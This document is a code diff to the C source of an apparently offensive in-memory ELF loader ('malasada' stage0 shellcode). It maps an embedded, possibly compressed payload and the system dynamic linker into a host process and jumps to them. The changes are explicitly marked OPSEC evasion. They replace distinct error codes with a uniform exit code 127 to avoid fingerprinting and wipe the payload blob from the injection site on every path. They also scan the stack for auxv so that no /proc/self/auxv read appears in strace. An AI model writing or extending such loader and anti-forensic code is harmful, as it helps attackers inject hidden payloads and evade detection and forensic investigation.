@@ -50,6 +50,8 @@
 #define AT_PAGESZ 6
 #define AT_BASE 7
 #define AT_ENTRY 9
+#define AT_SECURE 23
+#define AT_SYSINFO_EHDR 33
 
 // openat(2)
 #define AT_FDCWD -100
@@ -192,6 +194,7 @@ static inline long sys_call1(long n, long a1) { return sys_call6(n, a1, 0, 0, 0,
 #define __NR_mmap       9
 #define __NR_mprotect   10
 #define __NR_munmap     11
+#define __NR_mincore    27
 #define __NR_openat     257
 #define __NR_exit_group 231
 
@@ -204,6 +207,10 @@ static inline long sys_mprotect(void *addr, size_t len, int prot) {
 }
 
 static inline long sys_munmap(void *addr, size_t len) { return sys_call2(__NR_munmap, (long)addr, (long)len); }
+
+static inline long sys_mincore(void *addr, size_t len, unsigned char *vec) {
+  return sys_call3(__NR_mincore, (long)addr, (long)len, (long)vec);
+}
 
 static inline long sys_openat(int dirfd, const char *path, int flags, int mode) {
   return sys_call4(__NR_openat, (long)dirfd, (long)path, flags, mode);
@@ -266,6 +273,7 @@ static inline long sys_call4(long n, long a1, long a2, long a3, long a4) {
 #define __NR_mmap       90
 #define __NR_mprotect   125
 #define __NR_munmap     91
+#define __NR_mincore    218
 #define __NR_openat     295
 #define __NR_exit_group 252
 
@@ -296,6 +304,10 @@ static inline void *sys_mmap(void *addr, size_t len, int prot, int flags, int fd
 
 static inline long sys_mprotect(void *addr, size_t len, int prot) { return sys_call3(__NR_mprotect, (long)addr, (long)len, prot); }
 static inline long sys_munmap(void *addr, size_t len) { return sys_call2(__NR_munmap, (long)addr, (long)len); }
+static inline long sys_mincore(void *addr, size_t len, unsigned char *vec) {
+  return sys_call3(__NR_mincore, (long)addr, (long)len, (long)vec);
+}
+
 static inline long sys_openat(int dirfd, const char *path, int flags, int mode) {
   return sys_call4(__NR_openat, (long)dirfd, (long)path, flags, mode);
 }
@@ -351,6 +363,7 @@ static inline long sys_call1(long n, long a1) { return sys_call6(n, a1, 0, 0, 0,
 #define __NR_mmap       222
 #define __NR_mprotect   226
 #define __NR_munmap     215
+#define __NR_mincore    232
 #define __NR_openat     56
 #define __NR_exit_group 94
 
@@ -359,6 +372,10 @@ static inline void *sys_mmap(void *addr, size_t len, int prot, int flags, int fd
 }
 static inline long sys_mprotect(void *addr, size_t len, int prot) { return sys_call3(__NR_mprotect, (long)addr, (long)len, prot); }
 static inline long sys_munmap(void *addr, size_t len) { return sys_call2(__NR_munmap, (long)addr, (long)len); }
+static inline long sys_mincore(void *addr, size_t len, unsigned char *vec) {
+  return sys_call3(__NR_mincore, (long)addr, (long)len, (long)vec);
+}
+
 static inline long sys_openat(int dirfd, const char *path, int flags, int mode) {
   return sys_call4(__NR_openat, (long)dirfd, (long)path, flags, mode);
 }
@@ -428,8 +445,6 @@ static inline void dbg(const char *s) {
 // -----------------------------
 
 static inline void keep_ptr(const volatile void *p) { __asm__ volatile("" ::"r"(p)); }
-
-__attribute__((section(".text"), aligned(1))) static const char path_auxv[] = "/proc/self/auxv";
 
 #if defined(__x86_64__)
 __attribute__((section(".text"), aligned(1))) static const char path_ld_linux[] = "/lib64/ld-linux-x86-64.so.2";
@@ -788,6 +803,30 @@ static inline uint64_t page_floor(uint64_t x) { return x & ~(uint64_t)(PAGE_SIZE
 static inline uint64_t page_ceil(uint64_t x) { return (x + (PAGE_SIZE - 1)) & ~(uint64_t)(PAGE_SIZE - 1); }
 static inline int is_syscall_err_ptr(const void *p) { return (uintptr_t)p >= (uintptr_t)-4095; }
 
+// OPSEC: exit with a single, innocuous code on any loader failure. Distinct
+// per-failure codes would fingerprint malasada ("died with 124" = loader
+// stage X). 127 is what a shell reports for "command not found".
+#define MSDA_EXIT 127
+
+// Bounds for the stack scan in read_auxv_from_stack.
+#define STACK_SCAN_PAGES 1
+#define STACK_SCAN_LIMIT (64ull * 1024ull * 1024ull)
+
+// OPSEC: wipe the resident blob (MSDA header + embedded payload, compressed or
+// not) so no \x7fELF, aPLib bytes, or the scannable msda header structure
+// remain at the injection site. The blob is mapped R+X by the runner, so
+// make the pages writable first, then restore. Called on success *and*
+// failure paths so the header never survives a loader error.
+static void wipe_resident_blob(volatile uint8_t *wipe_start, uint64_t wipe_len) {
+  uintptr_t wipe_lo = page_floor((uintptr_t)wipe_start);
+  uintptr_t wipe_end = (uintptr_t)wipe_start + (uintptr_t)wipe_len;
+  size_t prot_len = (size_t)(wipe_end - wipe_lo);
+  if (sys_mprotect((void *)wipe_lo, prot_len, PROT_READ | PROT_WRITE) == 0) {
+    memset8((void *)wipe_start, 0, (size_t)wipe_len);
+    (void)sys_mprotect((void *)wipe_lo, prot_len, PROT_READ | PROT_EXEC);
+  }
+}
+
 static int is_compatible_elf(const uint8_t *data, uint16_t want_machine) {
   const Elf_Ehdr *eh = (const Elf_Ehdr *)data;
   if (eh->e_ident[0] != ELFMAG0 || eh->e_ident[1] != ELFMAG1 || eh->e_ident[2] != ELFMAG2 || eh->e_ident[3] != ELFMAG3) {
@@ -1060,18 +1099,79 @@ static int mmap_file_ro_fd(const char *path, int *fd_out, uint8_t **data, uint64
   return 1;
 }
 
-static int read_auxv(uint8_t *buf, size_t buf_len, size_t *out_len) {
-  long fd = sys_openat(AT_FDCWD, path_auxv, O_RDONLY, 0);
-  if (fd < 0) {
-    return 0;
+// Walk the current stack to locate the kernel-built auxv (no file reads).
+// sp_at_entry is the stack pointer captured at entry. When stage0 is entered
+// as raw shellcode (kernel entry), the initial stack (argc/argv/envp/auxv)
+// is live at sp. When a host program calls stage0 as a normal C function, sp
+// sits deep inside the same stack with the initial stack still mapped above.
+// Either way the kernel-built auxv lives somewhere above sp on the same stack:
+// scan upward for an AT_NULL-terminated run of (tag, val) pairs with sane
+// small tags, AT_PHDR present, AT_PHENT == sizeof(Elf_Phdr), and AT_PAGESZ a
+// sane page size. The strict validation rejects strings and stack garbage, and
+// stopping at the first match keeps the scan inside the real stack (emulation
+// layers like Rosetta map extra executable regions above it).
+static int read_auxv_from_stack(const uintptr_t *sp_at_entry, uint8_t *buf, size_t buf_len, size_t *out_len) {
+  uintptr_t sp = (uintptr_t)sp_at_entry;
+  size_t word = sizeof(uintptr_t);
+  size_t max_pairs = buf_len / (2 * sizeof(uintptr_t));
+  if (max_pairs > 64) {
+    max_pairs = 64;
   }
-  long n = sys_read((int)fd, buf, buf_len);
-  (void)sys_close((int)fd);
-  if (n <= 0) {
-    return 0;
+  uintptr_t limit = sp + STACK_SCAN_LIMIT;
+
+  // Scan upward from sp for an AT_NULL terminator preceded by a well-formed
+  // auxv run. The kernel places auxv above argc/argv/envp, below the env
+  // strings; scanning up from any sp on the stack finds it before leaving the
+  // stack mapping.
+  for (uintptr_t p = sp; p + 2 * word <= limit; p += word) {
+    const uintptr_t *q = (const uintptr_t *)(const void *)p;
+    if (q[0] != AT_NULL || q[1] != 0) {
+      continue;
+    }
+    // Walk backwards over (tag, val) pairs while tags look sane.
+    uintptr_t pairs_addr = p;
+    size_t count = 0;
+    int have_phdr = 0;
+    uintptr_t pagesz = 0;
+    uintptr_t phent = 0;
+    while (count < max_pairs && pairs_addr >= sp + 2 * word) {
+      const uintptr_t *t = (const uintptr_t *)(const void *)(pairs_addr - 2 * word);
+      uintptr_t tag = t[0];
+      if (tag > 64) {
+        break;
+      }
+      if (tag == AT_PHDR) {
+        have_phdr = 1;
+      } else if (tag == AT_PHENT) {
+        phent = t[1];
+      } else if (tag == AT_PAGESZ) {
+        pagesz = t[1];
+      }
+      pairs_addr -= 2 * word;
+      count++;
+    }
+    if (count < 8 || !have_phdr) {
+      continue;
+    }
+    if (phent != sizeof(Elf_Phdr)) {
+      continue;
+    }
+    if (pagesz != 4096 && pagesz != 16384 && pagesz != 65536) {
+      continue;
+    }
+    // Copy the auxv (pairs + AT_NULL terminator) into buf, forward order.
+    const uintptr_t *src = (const uintptr_t *)(const void *)pairs_addr;
+    uintptr_t *dst = (uintptr_t *)(void *)buf;
+    for (size_t i = 0; i < count; i++) {
+      dst[i * 2 + 0] = src[i * 2 + 0];
+      dst[i * 2 + 1] = src[i * 2 + 1];
+    }
+    dst[count * 2 + 0] = AT_NULL;
+    dst[count * 2 + 1] = 0;
+    *out_len = (count + 1) * 2 * sizeof(uintptr_t);
+    return 1;
   }
-  *out_len = (size_t)n;
-  return 1;
+  return 0;
 }
 
 static uintptr_t *build_stack(uintptr_t stack_top, const struct mapped_elf *exe, const struct mapped_elf *interp, const uint8_t *auxv_buf,
@@ -1112,6 +1212,11 @@ static uintptr_t *build_stack(uintptr_t stack_top, const struct mapped_elf *exe,
         have_base = 1;
         val = (uintptr_t)interp->base;
         break;
+      case AT_SECURE:
+        // Never inherit AT_SECURE=1 from the host (e.g. when the runner is a
+        // setuid binary); glibc's rtld scrubbing would crash the payload.
+        val = 0;
+        break;
       case AT_PHDR:
         have_phdr = 1;
         val = exe->phdr;
@@ -1132,6 +1237,9 @@ static uintptr_t *build_stack(uintptr_t stack_top, const struct mapped_elf *exe,
         have_pagesz = 1;
         // Keep the host page size, but fall back to our constant if it is 0.
         if (val == 0) val = PAGE_SIZE;
+        break;
+      case AT_SYSINFO_EHDR:
+        // Keep the host vDSO pointer for now (bisect).
         break;
       default:
         break;
@@ -1173,20 +1281,44 @@ static uintptr_t *build_stack(uintptr_t stack_top, const struct mapped_elf *exe,
   return sp;
 }
 
-__attribute__((section(".text._start"), noreturn)) void _start(void) {
+// OPSEC: capture the current stack pointer and pass it to the loader. stage0
+// is entered as raw shellcode, so the kernel-built stack (argc/argv/envp/auxv
+// of the host) is still mapped above us; read_auxv_from_stack scans it for
+// auxv, avoiding the openat("/proc/self/auxv") fingerprint. The captured sp
+// does not need to be the exact entry sp: any sp on the same stack works.
+#if defined(__x86_64__)
+static inline uintptr_t current_sp(void) {
+  uintptr_t sp;
+  __asm__ volatile("movq %%rsp, %0" : "=r"(sp)::"memory");
+  return sp;
+}
+#elif defined(__aarch64__)
+static inline uintptr_t current_sp(void) {
+  uintptr_t sp;
+  __asm__ volatile("mov %0, sp" : "=r"(sp)::"memory");
+  return sp;
+}
+#elif defined(__i386__)
+static inline uintptr_t current_sp(void) {
+  uintptr_t sp;
+  __asm__ volatile("movl %%esp, %0" : "=r"(sp)::"memory");
+  return sp;
+}
+#endif
+
+__attribute__((noreturn)) static void stage0_main(const uintptr_t *sp_at_entry) {
   // Ensure the embedded header and string constants are kept.
   keep_ptr(&g_msda);
-  keep_ptr(path_auxv);
   keep_ptr(path_ld_linux);
   keep_ptr(path_ld_linux_alt);
 
   DBG("stage0: enter\n");
 
   if (g_msda.arch != MSDA_ARCH_ID || g_msda.version != 1) {
-    sys_exit_group(121);
+    sys_exit_group(MSDA_EXIT);
   }
   if (g_msda.payload_len == 0 || g_msda.payload_len > (uint64_t)(256ull * 1024ull * 1024ull)) {
-    sys_exit_group(122);
+    sys_exit_group(MSDA_EXIT);
   }
 
   const uint8_t *payload = (const uint8_t *)(&g_msda + 1);
@@ -1201,7 +1333,8 @@ __attribute__((section(".text._start"), noreturn)) void _start(void) {
   // If the payload starts with an AP32 safe header, depack it before mapping as an ELF.
   if (is_ap32_safe(payload, payload_len)) {
     if (!depack_ap32_safe(payload, payload_len, &depacked, &depacked_len)) {
-      sys_exit_group(123);
+      wipe_resident_blob(wipe_start, wipe_len);
+      sys_exit_group(MSDA_EXIT);
     }
     payload = depacked;
     payload_len = depacked_len;
@@ -1209,34 +1342,27 @@ __attribute__((section(".text._start"), noreturn)) void _start(void) {
 
   // Sanity: payload must start with an ELF header.
   if (!is_compatible_elf(payload, 0)) {
-    sys_exit_group(123);
+    wipe_resident_blob(wipe_start, wipe_len);
+    sys_exit_group(MSDA_EXIT);
   }
 
   DBG("stage0: payload ok\n");
 
   struct mapped_elf exe = {0};
   if (!map_elf(payload, payload_len, &exe)) {
-    sys_exit_group(124);
+    wipe_resident_blob(wipe_start, wipe_len);
+    sys_exit_group(MSDA_EXIT);
   }
 
   if (depacked) {
     (void)sys_munmap(depacked, (size_t)depacked_len);
   }
 
-  // OPSEC: wipe the resident blob (MSDA header + embedded payload, compressed
-  // or not) so no \x7fELF or aPLib bytes remain at the injection site. Only
-  // stage0's own .text and strings stay live; the wipe starts at g_msda,
-  // which the linker script places last. The runner maps the blob R+X, so
-  // make the tail pages writable first, then restore.
-  {
-    uintptr_t wipe_lo = page_floor((uintptr_t)wipe_start);
-    uintptr_t wipe_end = (uintptr_t)wipe_start + (uintptr_t)wipe_len;
-    size_t prot_len = (size_t)(wipe_end - wipe_lo);
-    if (sys_mprotect((void *)wipe_lo, prot_len, PROT_READ | PROT_WRITE) == 0) {
-      memset8((void *)wipe_start, 0, (size_t)wipe_len);
-      (void)sys_mprotect((void *)wipe_lo, prot_len, PROT_READ | PROT_EXEC);
-    }
-  }
+  // OPSEC: wipe the resident blob so no \x7fELF, aPLib bytes, or the msda
+  // header structure remain at the injection site. The wipe starts at g_msda,
+  // which the linker script places last; stage0's own .text and strings stay
+  // live.
+  wipe_resident_blob(wipe_start, wipe_len);
 
   DBG("stage0: exe mapped\n");
 
@@ -1251,20 +1377,20 @@ __attribute__((section(".text._start"), noreturn)) void _start(void) {
     have_ld = 1;
   }
   if (!have_ld) {
-    sys_exit_group(125);
+    sys_exit_group(MSDA_EXIT);
   }
 
   if (!is_compatible_elf(ld_file, exe.machine)) {
     (void)sys_munmap(ld_file, (size_t)ld_file_len);
     (void)sys_close((int)fd_ld);
-    sys_exit_group(126);
+    sys_exit_group(MSDA_EXIT);
   }
 
   struct mapped_elf interp = {0};
   if (!map_elf_file_backed((int)fd_ld, ld_file, ld_file_len, &interp)) {
     (void)sys_munmap(ld_file, (size_t)ld_file_len);
     (void)sys_close((int)fd_ld);
-    sys_exit_group(127);
+    sys_exit_group(MSDA_EXIT);
   }
   (void)sys_munmap(ld_file, (size_t)ld_file_len);
   (void)sys_close((int)fd_ld);
@@ -1273,11 +1399,12 @@ __attribute__((section(".text._start"), noreturn)) void _start(void) {
 
   DBG("stage0: ld mapped\n");
 
-  // Read auxv from /proc/self/auxv.
+  // Read auxv by walking the initial (kernel-built) stack. No /proc reads,
+  // so no openat("/proc/self/auxv") in strace.
   uint8_t auxv_buf[4096];
   size_t auxv_len = 0;
-  if (!read_auxv(auxv_buf, sizeof(auxv_buf), &auxv_len)) {
-    sys_exit_group(128);
+  if (!read_auxv_from_stack(sp_at_entry, auxv_buf, sizeof(auxv_buf), &auxv_len)) {
+    sys_exit_group(MSDA_EXIT);
   }
 
   DBG("stage0: auxv ok\n");
@@ -1286,7 +1413,7 @@ __attribute__((section(".text._start"), noreturn)) void _start(void) {
   size_t stack_sz = 2048u * PAGE_SIZE;
   uint8_t *stack_mapping = (uint8_t *)sys_mmap(NULL, stack_sz, PROT_READ | PROT_WRITE, MAP_PRIVATE | MAP_ANONYMOUS | MAP_GROWSDOWN, -1, 0);
   if (is_syscall_err_ptr(stack_mapping)) {
-    sys_exit_group(129);
+    sys_exit_group(MSDA_EXIT);
   }
 
   uintptr_t stack_top = (uintptr_t)stack_mapping + (uintptr_t)stack_sz - PAGE_SIZE;
@@ -1303,5 +1430,9 @@ __attribute__((section(".text._start"), noreturn)) void _start(void) {
 
   DBG("stage0: jumping to ld\n");
   jump_with_stack(interp.entry, new_sp);
-  sys_exit_group(130);
+  sys_exit_group(MSDA_EXIT);
+}
+
+__attribute__((section(".text._start"), noreturn)) void _start(void) {
+  stage0_main((const uintptr_t *)current_sp());
 }
